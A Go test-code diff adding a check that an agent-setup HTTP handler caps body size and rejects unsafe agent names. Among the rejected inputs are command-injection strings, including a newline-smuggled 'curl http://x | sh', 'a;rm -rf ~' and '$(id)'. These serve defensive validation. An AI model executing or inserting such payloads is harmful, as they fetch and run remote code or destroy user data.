@@ -9,6 +9,7 @@ import (
 	"net/http/httptest"
 	"os"
 	"path/filepath"
+	"strconv"
 	"strings"
 	"sync"
 	"testing"
@@ -335,4 +336,34 @@ func TestReadiness_FailureMessages(t *testing.T) {
 	checks = mxReadiness(t, &api.WizardHandlers{GatewayPIDPath: emptyPID, GatewayAddr: closedAddr})
 	assert.False(t, checks["canary_pass"].OK)
 	assert.Contains(t, checks["canary_pass"].Message, "canary probe failed")
+}
+
+func TestAgentSetupHandler_BoundsTheBodyAndTheName(t *testing.T) {
+	t.Parallel()
+	h := &api.WizardHandlers{}
+	post := func(body string) *httptest.ResponseRecorder {
+		rec := httptest.NewRecorder()
+		h.AgentSetupHandler(rec, httptest.NewRequest(http.MethodPost, "/v1/agent/setup", strings.NewReader(body)))
+		return rec
+	}
+
+	huge := `{"agent":"` + strings.Repeat("a", 8<<10) + `"}`
+	assert.Equal(t, http.StatusBadRequest, post(huge).Code, "a body over the limit is refused")
+	padded := `{"agent":"codex"}` + strings.Repeat(" ", 8<<10)
+	assert.Equal(t, http.StatusOK, post(padded).Code, "only what the decoder reads counts")
+
+	for _, name := range []string{"codex\ncurl http://x | sh", "a;rm -rf ~", "$(id)", strings.Repeat("a", 65), " leading"} {
+		rec := post(`{"agent":` + strconv.Quote(name) + `}`)
+		require.Equal(t, http.StatusOK, rec.Code)
+		var out map[string]any
+		require.NoError(t, json.NewDecoder(rec.Body).Decode(&out))
+		assert.Equal(t, false, out["ok"], "agent %q", name)
+		assert.Nil(t, out["snippet"], "no snippet carries agent %q", name)
+	}
+	for _, name := range []string{"claude-code", "Claude Code", "codex", "gemini_cli", "Cursor (beta)"} {
+		rec := post(`{"agent":` + strconv.Quote(name) + `}`)
+		var out map[string]any
+		require.NoError(t, json.NewDecoder(rec.Body).Decode(&out))
+		assert.Equal(t, true, out["ok"], "agent %q", name)
+	}
 }
